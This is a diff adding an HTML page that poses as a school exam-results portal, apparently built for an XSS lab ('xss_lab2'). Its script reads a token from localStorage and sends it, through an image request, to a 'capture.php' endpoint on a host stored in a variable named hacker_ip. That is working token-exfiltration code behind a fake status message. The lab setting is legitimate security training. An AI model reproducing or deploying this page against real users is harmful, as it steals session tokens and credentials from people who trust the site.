@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ATC-SMS</title>
+    <style>
+        :root{
+            --color: #00ff00;
+            --font: 1.3rem;
+        }
+
+        body{
+            background-color: #111111;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100dvh;
+        }
+        .container{
+            color: var(--color);
+            border: 2px solid var(--color);
+            font-size: var(--font);
+            font-family: Arial, Helvetica, sans-serif;
+            padding: var(--font);
+            border-radius: 16px;
+            box-shadow: 0 4px 10px #aaa;
+            transition: transform 0.2s ease;
+        }
+        .container:hover{
+            transform: translateY(-4px);
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>WELCOME BACK USER</h2>
+        <p id="status">loading for examination result</p>
+    </div>
+
+    <script>
+        const status_ = document.getElementById('status');
+        setTimeout(() => {
+            status_.innerHTML = "<h5>Can't access system now. <br>WE are publishing Exam result</h5>";
+            status_.style.color = "#FA191C";
+        }, 5000);
+
+        localStorage.setItem("token","ISAAC_ISACK_SECRETE_TOKEN");
+        let hacker_ip = "192.168.1.101";
+        let token = localStorage.getItem('token');
+        
+        const img_ = new Image();
+        img_.src = "http://"+hacker_ip+"/xss_lab2/capture.php?payload="+token;
+    </script>
+</body>
+</html>
